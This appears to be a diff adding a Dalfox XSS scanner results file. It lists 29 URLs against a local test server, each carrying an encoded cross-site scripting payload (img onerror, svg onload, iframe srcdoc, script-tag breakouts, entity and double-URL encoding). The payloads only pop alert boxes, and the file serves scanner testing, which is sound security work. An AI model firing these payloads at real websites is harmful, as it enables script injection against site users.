@@ -1,0 +1,33 @@
+: 
+original: 141
+: 29
+==================================================
+ #1: http://127.0.0.1:7000/xss/dom/domwrite?in=javascript%3Aalert%281%29
+ #2: http://127.0.0.1:7000/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+ #3: http://127.0.0.1:7000/xss/dom/domwrite?in=%3Balert%281%29%3B
+ #4: http://127.0.0.1:7000/xss/reflect/basic?in=%27%3Easd
+ #5: http://127.0.0.1:7000/xss/reflect/basic?in=%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60%3E
+ #6: http://127.0.0.1:7000/xss/reflect/basic?in=%27%3E%3Ca+href%3D%27javascript%26colon%3Balert%281%29%27%3Eclick
+ #7: http://127.0.0.1:7000/xss/reflect/basic?in=%22%3E%3Cd3%22%3C%22%2Fonclick%3D%22%3E%5Bconfirm%60%60%5D%22%3C%22%3Ez
+ #8: http://127.0.0.1:7000/xss/reflect/basic?in=%27%3E%3Ca+href%3Djavas%26%2399%3Bript%3Aalert%281%29%2Fclass%3Ddalfox%3Eclick
+ #9: http://127.0.0.1:7000/xss/reflect/basic?in=%22%3E%3Csvg%2Fclass%3D%22dalfox%22onLoad%3Dalert%281%29%3E
+ #10: http://127.0.0.1:7000/xss/reflect/basic_in_tag?in=%27%22%3E%3Ciframe+srcdoc%3D%22%3Cinput+onauxclick%3Dalert%281%29%3E%22+class%3Ddalfox%3E%3C%2Fiframe%3E
+ #11: http://127.0.0.1:7000/xss/reflect/doubq1?in=%2522%253E%253C%2569%2546%2572%2541%256D%2565%252F%2573%2572%2563%253D%256A%2561%2556%2561%2573%2563%2552%2569%2570%2574%253A%2561%256C%2565%2572%2574%2528%2531%2529%2520%2563%256C%2561%2573%2573%253D%2564%2561%256C%2566%256F%2578%253E%253C%252F%2569%2546%2572%2561%256D%2545%253E
+ #12: http://127.0.0.1:7000/xss/reflect/enc2?in=%27%3Easd
+ #13: http://127.0.0.1:7000/xss/reflect/enc2?in=%22%3Easd
+ #14: http://127.0.0.1:7000/xss/reflect/full1?in=%27%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60+class%3Ddalfox%3E
+ #15: http://127.0.0.1:7000/xss/reflect/js4_dq?in=%22%3Easd
+ #16: http://127.0.0.1:7000/xss/reflect/js6_sq_combo1?in=%27%3Easd
+ #17: http://127.0.0.1:7000/xss/reflect/js6_sq_combo1?in=%22%3Easd
+ #18: http://127.0.0.1:7000/xss/reflect/js_script_close?in=%27%3Easd
+ #19: http://127.0.0.1:7000/xss/reflect/js_script_close?in=%3C%2FScriPt%3E%3CsCripT+class%3Ddalfox%3Ealert%281%29%3C%2FsCriPt%3E
+ #20: http://127.0.0.1:7000/xss/dom/domwrite?in=javascript%3Aalert%281%29
+ #21: http://127.0.0.1:7000/xss/dom/domwrite?in=%3Balert%281%29%3B
+ #22: http://127.0.0.1:7000/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+ #23: http://127.0.0.1:7000/xss/reflect/onmouseover_unquoted?in=changeme5%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+ #24: http://127.0.0.1:7000/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+ #25: http://127.0.0.1:7000/xss/reflect/full1?in=change_me%27%3E%3Csvg%2Fclass%3D%27dalfox%27onLoad%3Dalert%281%29%3E
+ #26: http://127.0.0.1:7000/xss/reflect/doubq1?in=change_me2%2522%253E%253C%2564%2533%2522%253C%2522%252F%256F%256E%2563%256C%2569%2563%256B%253D%2522%2520%2563%256C%2561%2573%2573%253D%2564%2561%256C%2566%256F%2578%253E%255B%2563%256F%256E%2566%2569%2572%256D%2560%2560%255D%2522%253C%2522%253E%257A
+ #27: http://127.0.0.1:7000/xss/reflect/doubq1?in=change_me2%2522%253E%253C%2561%2520%2568%2572%2565%2566%253D%2522%256A%2561%2576%2561%2573%2563%2572%2569%2570%2574%2526%2563%256F%256C%256F%256E%253B%2561%256C%2565%2572%2574%2528%2531%2529%2522%253E%2563%256C%2569%2563%256B
+ #28: http://127.0.0.1:7000/xss/reflect/doubq1?in=change_me2%2522%253E%253C%2573%2576%2567%252F%254F%256E%254C%256F%2561%2564%253D%2522%2560%2524%257B%2570%2572%256F%256D%2570%2574%2560%2560%257D%2560%2522%2520%2563%256C%2561%2573%2573%253D%2564%2561%256C%2566%256F%2578%253E
+ #29: http://127.0.0.1:7000/xss/reflect/basic?in=2change%27%3E%3Csvg%2Fclass%3D%27dalfox%27onLoad%3Dalert%281%29%3E
